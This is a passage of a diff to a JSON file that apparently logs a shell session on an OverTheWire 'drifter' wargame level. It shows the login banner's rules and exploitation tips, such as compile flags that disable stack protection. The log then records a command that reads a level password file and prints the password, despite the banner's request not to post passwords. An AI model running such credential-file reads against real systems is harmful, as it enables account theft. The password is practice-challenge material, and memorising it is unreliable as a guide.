+      "    * USERNAMES are somegame0, somegame1, ...",
+      "",
+      "    * Most LEVELS are stored in /somegame/.",
+      "",
+      "    * PASSWORDS for each level are stored in /etc/somegame_pass/.",
+      "",
+      "",
+      "",
+      "  Write-access to homedirectories is disabled. It is advised to create a",
+      "",
+      "  working directory with a hard-to-guess name in /tmp/.  You can use the",
+      "",
+      "  command \"mktemp -d\" in order to generate a random and hard to guess",
+      "",
+      "  directory in /tmp/.  Read-access to both /tmp/ is disabled and to /proc",
+      "",
+      "  restricted so that users cannot snoop on eachother. Files and directories",
+      "",
+      "  with easily guessable or short names will be periodically deleted! The /tmp",
+      "",
+      "  directory is regularly wiped.",
+      "",
+      "  Please play nice:",
+      "",
+      "",
+      "",
+      "    * don't leave orphan processes running",
+      "",
+      "    * don't leave exploit-files laying around",
+      "",
+      "    * don't annoy other players",
+      "",
+      "    * don't post passwords or spoilers",
+      "",
+      "    * again, DONT POST SPOILERS!",
+      "",
+      "      This includes writeups of your solution on your blog or website!",
+      "",
+      "",
+      "",
+      "--[ Tips ]--",
+      "",
+      "",
+      "",
+      "  This machine has a 64bit processor and many security-features enabled",
+      "",
+      "  by default, although ASLR has been switched off.  The following",
+      "",
+      "  compiler flags might be interesting:",
+      "",
+      "",
+      "",
+      "    -m32                    compile for 32bit",
+      "",
+      "    -fno-stack-protector    disable ProPolice",
+      "",
+      "    -Wl,-z,norelro          disable relro",
+      "",
+      "",
+      "",
+      "  In addition, the execstack tool can be used to flag the stack as",
+      "",
+      "  executable on ELF binaries.",
+      "",
+      "",
+      "",
+      "  Finally, network-access is limited for most levels by a local",
+      "",
+      "  firewall.",
+      "",
+      "",
+      "",
+      "--[ Tools ]--",
+      "",
+      "",
+      "",
+      " For your convenience we have installed a few useful tools which you can find",
+      "",
+      " in the following locations:",
+      "",
+      "",
+      "",
+      "    * gef (https://github.com/hugsy/gef) in /opt/gef/",
+      "",
+      "    * pwndbg (https://github.com/pwndbg/pwndbg) in /opt/pwndbg/",
+      "",
+      "    * gdbinit (https://github.com/gdbinit/Gdbinit) in /opt/gdbinit/",
+      "",
+      "    * pwntools (https://github.com/Gallopsled/pwntools)",
+      "",
+      "    * radare2 (http://www.radare.org/)",
+      "",
+      "",
+      "",
+      "--[ More information ]--",
+      "",
+      "",
+      "",
+      "  For more information regarding individual wargames, visit",
+      "",
+      "  http://www.overthewire.org/wargames/",
+      "",
+      "",
+      "",
+      "  For support, questions or comments, contact us on discord or IRC.",
+      "",
+      "",
+      "",
+      "  Enjoy your stay!"
+     ]
+    },
+    {
+     "cmd": "id",
+     "out": [
+      "uid=19002(drifter2) gid=19002(drifter2) groups=19002(drifter2)"
+     ]
+    },
+    {
+     "cmd": "cat /etc/drifter_pass/drifter2 2>&1",
+     "out": [
+      "oet3UAY7aERFQiBzTxVCgVbHb5l0tqKR"
+     ]
+    },
+    {
+     "cmd": "exit",
+     "out": [
+      "logout",
+      "",
+      "Connection to drifter.labs.overthewire.org closed.",
+      "",
+      "",
+      "client$ exit",
+      "",
+      "",
+      "exit"
+     ]
+    }
+   ]
   }
  ],
  "goals": {}
